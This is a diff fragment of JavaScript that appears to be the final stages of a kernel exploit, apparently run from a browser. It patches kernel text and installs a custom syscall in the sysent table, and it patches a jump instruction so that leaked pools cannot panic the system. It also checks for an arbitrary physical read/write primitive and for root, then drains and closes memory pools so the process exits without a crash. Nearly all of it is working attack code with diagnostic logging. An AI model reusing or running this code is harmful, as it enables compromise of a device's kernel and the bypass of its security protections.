+                  RA.KXW.ok = (vbad === 0 && syOK
+                               && RA.KXW.sy_call.ok && Wn.ok && Wt.ok);
+                  CK("KXW4-REREAD", "after the eviction: " + vok
+                     + " patched value(s) still correct, " + vbad
+                     + " not; sy_call " + hx(vs_hi, vs_lo)
+                     + " ok=" + syOK
+                     + (vbad ? ("  ||  " + vtxt.join("  |  ")) : ""));
+                  out.KXSELF = { kpb: KX_KPB, txt: KX_TXT >>> 0 };
+                  CK("KXW5-VERDICT", RA.KXW.ok
+                     ? ("KERNEL PATCHED: 25 text sites + sysent[11] "
+                        + "(sy_call = kbase+0x170a56 = "
+                        + hx(0xffffffff, kexLo)
+                        + ", narg 2, thrcnt 1). syscall 11 is armed "
+                        + "and was NOT called from here.")
+                     : "INCOMPLETE -- see KXW4; do not call syscall 11.");
+
+                  if (RA.KXW.JLE === true) {
+                    sr.VERDICT = "SAFE-TO-DIE"; sr.SAFE = true;
+                    sr.method = "jle -> jmp at .text rva 0x427df0";
+                    try { window.__SR_SAFE = true; window.__SR = sr; }
+                    catch (e9) { }
+                    CK("SR-TEXT", "82627df0 now reads 90e92d010000 and it "
+                       + "verified after the eviction. The blockpool "
+                       + "destructor's DMEM release walk is unreachable "
+                       + "for EVERY pool in the system, so no process "
+                       + "exit can panic. The jump target is unchanged "
+                       + "(82627F23), so the unlink, the "
+                       + "dword_FFFFFFFF844CD270[idx] decrement, the "
+                       + "mtx_unlock and the free(pool) all still run. "
+                       + "Cost: DMEM blocks leak until reboot.");
+                  } else {
+                    CK("SR-TEXT", "the jle->jmp patch did NOT verify (JLE="
+                       + RA.KXW.JLE + ") -- falling back to pinning "
+                       + "f_count on each pool that is still open.");
+                  }
+                }
+              } catch (kxE) {
+                RA.KX.EXC = "" + kxE;
+                CK("KX-EXC", "stopped at step '" + RA.KX.step
+                   + "': " + kxE);
+              }
+              })();
+              } else {
+                CK("KX-SKIP", "not enough VA budget left for the kernel hunt -- the kexec stage did not run");
+              }
+
+              for (var srk = 0; srk < keep.length; srk++) srNote(keep[srk]);
+              srRun(srLeft, "post-kexec");
+              RA.summary = { dmap_hi: RA.DMAP_HI, mypid: RA.MYPID,
+                             procs: RA.procs.length,
+                             bfs_rounds: RA.bfs.length,
+                             va_blocks_used: RA.cursor,
+                             va_blocks_cap: RA.cap_blocks,
+                             slide: RA.slide, ours: RA.OURS,
+                             ROOT: !!(RA.ROOT && RA.ROOT.ROOT) };
+              CK("R-SUMMARY", "procs " + RA.procs.length + " | bfs "
+                 + RA.bfs.length + " | VA " + RA.cursor + "/" + RA.cap_blocks
+                 + " blocks | slide "
+                 + (RA.slide ? RA.slide.slide : "unknown") + " | ROOT "
+                 + !!(RA.ROOT && RA.ROOT.ROOT));
+            }
+            if (false) {
+
+              PH.page_r1 = dws(wmp.va, 32);
+              p.read4(wmp.va.add32(0x1800));
+              PH.page_r2 = dws(wmp.va, 32);
+              PH.page_at_0x1000 = dws(wmp.va.add32(0x1000), 8);
+              var nz = 0;
+              for (var pz = 0; pz < 32; pz++) {
+                if (PH.page_r1[pz] !== "0x0") nz++;
+                if (PH.page_r2[pz] !== "0x0") nz++;
+              }
+              PH.nonzero_dwords = nz;
+
+              p.write4(wmp.va.add32(0x40), 0xC0DE1404);
+              p.read4(wmp.va.add32(0x1800));
+              PH.magic_r1 = h32(p.read4(wmp.va.add32(0x40)));
+              p.read4(wmp.va.add32(0x1800));
+              PH.magic_r2 = h32(p.read4(wmp.va.add32(0x40)));
+              PH.WRITABLE = (PH.magic_r1 === "0xc0de1404")
+                         || (PH.magic_r2 === "0xc0de1404");
+              PH.PHYS_OK = PH.WRITABLE;
+              PH.reading2 = PH.WRITABLE
+                ? "THE WRAPPED MAPPING IS READ/WRITE. With the full 48-bit wrap "
+                + "the base is 0xFFFFFFFFFFFF0000 regardless of its old value, "
+                + "so this VA is physical (desc<<16)-0x10000 and desc came from "
+                + "the forged bitmap path => physical 0. That is an arbitrary "
+                + "physical WRITE at desc = (P + 0x10000) >> 16."
+                : "the magic did not read back -- the mapping is not usable; "
+                + "quote map654, errno654 and the counters, do not conclude.";
+              PH.reading = nz > 0
+                ? "NON-ZERO DATA at the wrapped physical address. A blockpool "
+                + "page is bzero'd by pgo_alloc, so content that is not zero "
+                + "did NOT come from DMEM -- the PTE points somewhere else, "
+                + "which is the wrap working. Quote page_r1/page_r2."
+                : "all zero. That is what a normal freshly-bzero'd DMEM block "
+                + "also looks like, so it neither proves nor refutes the wrap. "
+                + "The decisive follow-up is a J whose predicted physical holds "
+                + "known kernel bytes.";
+              CK("PHYS-READ", "nonzero dwords " + nz + " of 64; r1[0..3] "
+                 + PH.page_r1.slice(0, 4).join(","));
+            }
+          }
+        }
+        out.I_phys = PH;
+      }
+
+      out.H_keep = { A: cnt(WIN.Afd), V: cnt(WIN.Vfd), W: cnt(WIN.Wfd),
+        A_safe_to_close: sum0(cnt(WIN.Afd)), V_safe_to_close: sum0(cnt(WIN.Vfd)),
+        W_safe_to_close: sum0(cnt(WIN.Wfd)),
+        note: "left OPEN on purpose. Do NOT close the page while a false "
+            + "safe_to_close is listed -- the destructor would descend a "
+            + "bitmap with no bits and tzcnt has no zero check." };
+      CK("KEEP", "A " + out.H_keep.A + " V " + out.H_keep.V + " W " + out.H_keep.W);
+    }
+  } catch (ex) { out.EXC = "" + ex; CK("EXC", "" + ex); }
+
+  CK("TEARDOWN", "draining and closing " + pools.length + " pools, keeping "
+     + keep.length);
+  var td = { kept: [], closed: 0, failures: [] };
+  try {
+    for (var t3 = 0; t3 < pools.length; t3++) {
+      var fd = pools[t3], isKeep = false;
+      for (var kk = 0; kk < keep.length; kk++) if (keep[kk] === fd) isKeep = true;
+      if (isKeep) { td.kept.push("fd" + fd + " OPEN on purpose (" + cnt(fd) + ")");
+        srNote(fd); continue; }
+
+      var prev = null, guard = 0, stalled = false, steps = [];
+      while (guard++ < 8) {
+        var c = ("" + cnt(fd)).split(",");
+        if (c.length !== 4) { stalled = true; break; }
+        var sfree = (parseInt(c[0],16)|0) + (parseInt(c[1],16)|0);
+        if (sfree === 0) break;
+        if (prev !== null && sfree >= prev) { stalled = true;
+          steps.push("stalled at " + sfree); break; }
+        prev = sfree;
+        CK("DRAIN", "fd" + fd + " free sum " + sfree + ", borrowing one");
+        var md = callAddr(WANT[477].addr, 0, 0x200000, PROT, SHR, fd, 0);
+        if ((md.lo|0) === -1) { stalled = true;
+          steps.push("mmap failed errno " + E()); break; }
+        steps.push(hx(md.hi, md.lo) + " -> " + cnt(fd));
+      }
+      var af = cnt(fd);
+      if (!sum0(af)) {
+        td.failures.push("fd" + fd + " LEFT OPEN, counters " + af
+          + (stalled ? " (drain stalled: " + steps.join(" | ") + ")" : ""));
+        td.kept.push("fd" + fd + " left open because the drain stalled at " + af);
+        srNote(fd);
+        CK("NO-CLOSE", "fd" + fd + " left open, " + af
+           + " -- closing it would run 82627DA0 on an empty bitmap");
+        continue;
+      }
+      CK("CLOSE", "fd" + fd + " drained to " + af + ", closing");
+      var rcc = callAddr(WANT[6].addr, fd).i32|0;
+      if (rcc === 0) td.closed++;
+      else { td.failures.push("fd" + fd + " close " + rcc + " after " + af);
+             srNote(fd); }
+    }
+
+    td.nb_closed = 0; td.nb_skipped = [];
+    if (typeof gpool !== "undefined") {
+      CK("NB-CLOSE", "closing " + gpool.length + " neighbourhood pools, reverse");
+      for (var n1 = gpool.length - 1; n1 >= 0; n1--) {
+        var nfd = gpool[n1], nc = cnt(nfd);
+        if (!sum0(nc)) {
+          td.nb_skipped.push("fd" + nfd + " LEFT OPEN, counters " + nc);
+          srNote(nfd);
+          continue;
+        }
+        if ((callAddr(WANT[6].addr, nfd).i32|0) === 0) td.nb_closed++;
+        else { td.nb_skipped.push("fd" + nfd + " close failed"); srNote(nfd); }
+      }
+      if (!td.nb_skipped.length) td.nb_skipped = "none";
+      CK("NB-DONE", td.nb_closed + " of " + gpool.length + " closed, skipped "
+         + td.nb_skipped);
+    }
+    if (!td.failures.length) td.failures = "none";
+    td.close_dmem = callAddr(WANT[6].addr, dfd).i32|0;
+  } catch (ex2) { td.EXC = "" + ex2; CK("TEARDOWN-EXC", "" + ex2); }
+
+  srRun(srLeft, "post-teardown");
+
+  r.Z = out; r.Z_teardown = td;
+  CK("END", "fire BH complete, GATE=" + (out.F_GATE ? "pass" : "none")
+     + " TRIPLE=" + (out.G_triple ? out.G_triple.TRIPLE : "n/a")
+     + " SAFE-RELEASE=" + sr.VERDICT
+     + " (exit is " + (sr.SAFE ? "SAFE" : "NOT SAFE") + ")");
+  return r;
+})()
